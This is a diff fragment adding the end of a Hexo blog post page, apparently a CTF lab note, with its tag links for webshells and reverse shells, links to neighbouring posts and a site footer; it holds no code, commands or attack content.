+                         <span>Do you believe in <strong>DESTINY</strong>?</span>
+                     </p>
+                
+
+            </section>
+        
+        <section class="post-tags">
+            <div>
+                <span>Tag(s):</span>
+                <span class="tag">
+                    
+                    
+                        <a href="/tags/CTF/"># CTF</a>
+                    
+                        <a href="/tags/webshell/"># webshell</a>
+                    
+                        <a href="/tags/%E5%8F%8D%E5%BC%B9shell/"># 反弹shell</a>
+                    
+                        <a href="/tags/%E5%AE%9E%E9%AA%8C%E8%AE%B0%E5%BD%95/"># 实验记录</a>
+                    
+                        
+                </span>
+            </div>
+            <div>
+                <a href="javascript:window.history.back();">back</a>
+                <span>· </span>
+                <a href="/">home</a>
+            </div>
+        </section>
+        <section class="post-nav">
+            
+                <a class="prev" rel="prev" href="/2026/12/28/Steam%E5%81%87%E7%BA%A2%E4%BF%A1%E5%8F%96%E8%AF%81%E5%A4%8D%E7%9B%98/">你的 Steam“红信”，可能不是真的：一次创意工坊 mod 投毒的取证复盘</a>
+            
+            
+            <a class="next" rel="next" href="/2026/11/27/Linux%E5%91%BD%E4%BB%A4%E9%80%9F%E6%9F%A5%E8%A1%A8/">Linux命令速查表（考场版）</a>
+            
+        </section>
+
+
+    </article>
+</div>
+
+            </div>
+            <footer id="footer" class="footer">
+    <div class="copyright">
+        <span>© John Doe | Powered by <a href="https://hexo.io" target="_blank">Hexo</a> & <a href="https://github.com/Siricee/hexo-theme-Chic" target="_blank">Chic</a></span>
+    </div>
+</footer>
+
+    </div>
+</body>
+
+</html>
